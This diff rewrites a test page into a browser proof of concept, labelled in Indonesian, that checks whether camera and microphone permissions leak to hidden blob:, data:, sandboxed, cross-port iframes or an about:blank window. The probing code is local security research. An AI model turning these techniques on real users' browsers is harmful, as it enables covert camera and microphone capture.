@@ -3,39 +3,278 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>SpeechSynthesis Post-Navigation PoC</title>
+<title>Cross-Origin Permission Leak PoC</title>
 <style>
-  body { font-family: system-ui; text-align: center; padding: 60px; background: #0d1117; color: #c9d1d9; }
-  button { padding: 15px 30px; font-size: 18px; cursor: pointer; background: #1f6feb; color: #fff; border: none; border-radius: 8px; }
-  button:active { background: #1958c7; }
-  #status { margin-top: 20px; color: #8b949e; }
+  * { margin:0; padding:0; box-sizing:border-box; }
+  body {
+    font-family: system-ui, sans-serif;
+    background: #0d1117; color: #c9d1d9;
+    padding: 24px; min-height: 100vh;
+  }
+  h1 { color: #58a6ff; font-size: 1.3em; margin-bottom: 4px; }
+  .sub { color: #8b949e; font-size: 0.82em; margin-bottom: 20px; }
+  .card {
+    background: #161b22; border: 1px solid #30363d;
+    border-radius: 8px; padding: 14px; margin-bottom: 12px;
+  }
+  .card h3 { font-size: 0.95em; margin-bottom: 6px; }
+  button {
+    padding: 10px 20px; background: #1f6feb; color: #fff;
+    border: none; border-radius: 6px; font-size: 0.9em;
+    cursor: pointer; margin: 4px;
+  }
+  button:active { opacity: 0.8; }
+  button.red { background: #da3633; }
+  .log {
+    margin-top: 16px; background: #0d1117; border: 1px solid #30363d;
+    border-radius: 8px; padding: 12px; font-family: monospace;
+    font-size: 0.75em; max-height: 250px; overflow-y: auto;
+    white-space: pre-wrap; color: #8b949e;
+  }
+  .ok { color: #2dd4bf; }
+  .fail { color: #f87171; }
+  .warn { color: #f0ad4e; }
+  .info { color: #8b949e; }
+  #preview { max-width: 300px; margin-top: 10px; border-radius: 6px; }
 </style>
 </head>
 <body>
 
-<h2>SpeechSynthesis Post-Navigation Test</h2>
-<p>Apakah TTS tetap bicara setelah halaman navigate?</p>
-<button onclick="runTest()">▶ Run Test</button>
-<div id="status">Tap button to start</div>
+<h1>🔐 Cross-Origin Permission Leak PoC</h1>
+<p class="sub">Test: apakah camera/mic permission dari origin A bocor ke origin B?</p>
+
+<!-- STEP 1 -->
+<div class="card">
+  <h3>Step 1 — Grant permission di origin ini</h3>
+  <p class="sub">Klik untuk grant camera access di origin saat ini (localhost)</p>
+  <button onclick="grantHere()">📷 Grant Camera</button>
+  <button onclick="grantMic()">🎤 Grant Mic</button>
+  <video id="preview" autoplay playsinline muted></video>
+</div>
+
+<!-- STEP 2 -->
+<div class="card">
+  <h3>Step 2 — Query permission dari cross-origin iframe</h3>
+  <p class="sub">Iframe dari origin berbeda mencoba akses camera/mic tanpa prompt</p>
+  <button onclick="testBlobOrigin()">Test blob: origin</button>
+  <button onclick="testDataOrigin()">Test data: origin</button>
+  <button onclick="testSandboxed()">Test sandboxed iframe</button>
+  <button class="red" onclick="testCrossOrigin()">Test cross-origin</button>
+</div>
+
+<!-- STEP 3 -->
+<div class="card">
+  <h3>Step 3 — Post-navigation permission persistence</h3>
+  <p class="sub">Navigasi ke origin lain, lalu cek apakah permission masih aktif</p>
+  <button onclick="testNavigation()">Test navigation leak</button>
+</div>
+
+<div class="log" id="log"></div>
 
 <script>
-function runTest() {
-  var status = document.getElementById('status');
+(function () {
+  'use strict';
 
-  var u = new SpeechSynthesisUtterance(
-    'one two three four five six seven eight nine ten eleven twelve thirteen fourteen fifteen'
-  );
-  u.lang = 'en-US';
-  u.rate = 0.8;
+  var logEl = document.getElementById('log');
+  var currentStream = null;
 
-  status.textContent = 'Speaking, then navigating to about:blank...';
+  function log(msg, cls) {
+    var ts = new Date().toLocaleTimeString();
+    var d = document.createElement('div');
+    d.className = cls || 'info';
+    d.textContent = '[' + ts + '] ' + msg;
+    logEl.prepend(d);
+  }
 
-  speechSynthesis.speak(u);
+  // ── Step 1: Grant camera/mic di origin ini ──
+  window.grantHere = function () {
+    log('Requesting camera on current origin: ' + location.origin, 'info');
+    navigator.mediaDevices.getUserMedia({ video: true })
+      .then(function (stream) {
+        currentStream = stream;
+        document.getElementById('preview').srcObject = stream;
+        log('✓ Camera GRANTED on ' + location.origin, 'ok');
+        queryPermission('camera');
+      })
+      .catch(function (e) {
+        log('✗ Camera denied: ' + e.message, 'fail');
+      });
+  };
 
-  setTimeout(function () {
-    window.location.replace('about:blank');
-  }, 300);
-}
+  window.grantMic = function () {
+    log('Requesting mic on current origin: ' + location.origin, 'info');
+    navigator.mediaDevices.getUserMedia({ audio: true })
+      .then(function (stream) {
+        log('✓ Mic GRANTED on ' + location.origin, 'ok');
+        queryPermission('microphone');
+      })
+      .catch(function (e) {
+        log('✗ Mic denied: ' + e.message, 'fail');
+      });
+  };
+
+  function queryPermission(name) {
+    if (navigator.permissions && navigator.permissions.query) {
+      navigator.permissions.query({ name: name }).then(function (p) {
+        log('Permission [' + name + '] state: ' + p.state, p.state === 'granted' ? 'ok' : 'info');
+      }).catch(function () {});
+    }
+  }
+
+  // ── Step 2: Cross-origin iframe tests ──
+
+  // Test via blob: URL (null origin)
+  window.testBlobOrigin = function () {
+    log('── Testing blob: origin (null origin) ──', 'warn');
+    var code = iframeTestCode('blob (null origin)');
+    var blob = new Blob([code], { type: 'text/html' });
+    var url = URL.createObjectURL(blob);
+    injectIframe(url, 'blob-frame');
+  };
+
+  // Test via data: URL (null origin)
+  window.testDataOrigin = function () {
+    log('── Testing data: origin (null origin) ──', 'warn');
+    var code = iframeTestCode('data (null origin)');
+    injectIframe('data:text/html;charset=utf-8,' + encodeURIComponent(code), 'data-frame');
+  };
+
+  // Test via sandboxed iframe (same origin but sandboxed)
+  window.testSandboxed = function () {
+    log('── Testing sandboxed iframe ──', 'warn');
+    var code = iframeTestCode('sandboxed iframe');
+    var blob = new Blob([code], { type: 'text/html' });
+    var url = URL.createObjectURL(blob);
+    injectIframe(url, 'sandbox-frame', true);
+  };
+
+  // Test cross-origin (requires second localhost port)
+  window.testCrossOrigin = function () {
+    var port = location.port === '8080' ? '8081' : '8080';
+    var crossUrl = location.protocol + '//localhost:' + port + '/cross-origin-probe.html';
+    log('── Testing cross-origin: localhost:' + port + ' ──', 'warn');
+    log('Pastikan server kedua jalan di port ' + port, 'info');
+    injectIframe(crossUrl, 'cross-frame');
+  };
+
+  function iframeTestCode(label) {
+    return '<!DOCTYPE html><html><body><script>' +
+      'var label = "' + label + '";' +
+      'function report(msg) { parent.postMessage({poc: "perm-leak", msg: msg}, "*"); }' +
+      'report("Iframe [" + label + "] loaded, origin: " + (location.origin || "null"));' +
+      // Query permission state
+      'if (navigator.permissions && navigator.permissions.query) {' +
+      '  navigator.permissions.query({name: "camera"}).then(function(p) {' +
+      '    report("Permission query [camera] in " + label + ": " + p.state);' +
+      '    if (p.state === "granted") report("⚠ LEAK: camera permission visible from " + label);' +
+      '  }).catch(function(e) { report("Permission query blocked in " + label + ": " + e.message); });' +
+      '}' +
+      // Try getUserMedia
+      'if (navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {' +
+      '  navigator.mediaDevices.getUserMedia({video: true}).then(function(s) {' +
+      '    report("⚠ BYPASS: Camera stream obtained in " + label + " WITHOUT prompt!");' +
+      '    s.getTracks().forEach(function(t) { t.stop(); });' +
+      '  }).catch(function(e) {' +
+      '    report("getUserMedia blocked in " + label + ": " + e.name);' +
+      '  });' +
+      '}' +
+      '<\/script></body></html>';
+  }
+
+  function injectIframe(url, id, sandbox) {
+    var old = document.getElementById(id);
+    if (old) old.remove();
+
+    var f = document.createElement('iframe');
+    f.id = id;
+    f.style.cssText = 'width:0;height:0;border:0;position:absolute;';
+    f.src = url;
+
+    if (sandbox) {
+      f.sandbox = 'allow-scripts';
+    }
+
+    document.body.appendChild(f);
+
+    setTimeout(function () {
+      if (!document.getElementById(id)) return;
+      log('Iframe [' + id + '] test complete (timeout)', 'info');
+    }, 5000);
+  }
+
+  // Listen for iframe results
+  window.addEventListener('message', function (e) {
+    if (e.data && e.data.poc === 'perm-leak') {
+      var msg = e.data.msg;
+      var cls = 'info';
+      if (msg.indexOf('BYPASS') !== -1 || msg.indexOf('LEAK') !== -1) cls = 'ok';
+      else if (msg.indexOf('blocked') !== -1 || msg.indexOf('denied') !== -1) cls = 'fail';
+      log(msg, cls);
+    }
+  });
+
+  // ── Step 3: Navigation persistence test ──
+  window.testNavigation = function () {
+    log('── Testing post-navigation permission persistence ──', 'warn');
+
+    // Store flag before navigating
+    sessionStorage.setItem('perm-test', 'pending');
+
+    // Check if we returned from navigation
+    if (sessionStorage.getItem('perm-result')) {
+      log('Previous result: ' + sessionStorage.getItem('perm-result'), 'ok');
+      sessionStorage.removeItem('perm-result');
+      return;
+    }
+
+    log('Will query permission state after navigating to about:blank and back', 'info');
+    log('Opening test in new window...', 'info');
+
+    var w = window.open('about:blank');
+    if (!w) {
+      log('Popup blocked — try allowing popups', 'fail');
+      return;
+    }
+
+    setTimeout(function () {
+      try {
+        w.document.write(
+          '<script>' +
+          'if (navigator.permissions) {' +
+          '  navigator.permissions.query({name:"camera"}).then(function(p) {' +
+          '    opener.postMessage({poc:"perm-leak", msg:"about:blank camera state: " + p.state}, "*");' +
+          '    if (p.state === "granted") opener.postMessage({poc:"perm-leak", msg:"⚠ LEAK: permission persisted on about:blank!"}, "*");' +
+          '  }).catch(function(e) {' +
+          '    opener.postMessage({poc:"perm-leak", msg:"about:blank query blocked: " + e.message}, "*");' +
+          '  });' +
+          '}' +
+          'if (navigator.mediaDevices) {' +
+          '  navigator.mediaDevices.getUserMedia({video:true}).then(function(s) {' +
+          '    opener.postMessage({poc:"perm-leak", msg:"⚠ BYPASS: camera obtained on about:blank!"}, "*");' +
+          '    s.getTracks().forEach(function(t){t.stop();});' +
+          '  }).catch(function(e) {' +
+          '    opener.postMessage({poc:"perm-leak", msg:"about:blank getUserMedia: " + e.name}, "*");' +
+          '  });' +
+          '}' +
+          'setTimeout(function(){close();}, 3000);' +
+          '<\/script>'
+        );
+        w.document.close();
+      } catch (e) {
+        log('Cross-origin write blocked: ' + e.message, 'fail');
+      }
+    }, 500);
+  };
+
+  // ── Init ──
+  log('=== Cross-Origin Permission Leak PoC ===', 'info');
+  log('Origin: ' + location.origin, 'info');
+  log('UA: ' + navigator.userAgent, 'info');
+  log('', 'info');
+  log('Step 1: Grant camera/mic di origin ini', 'info');
+  log('Step 2: Cek apakah permission bocor ke origin lain', 'info');
+  log('Step 3: Cek apakah permission persist setelah navigasi', 'info');
+})();
 </script>
 </body>
 </html>
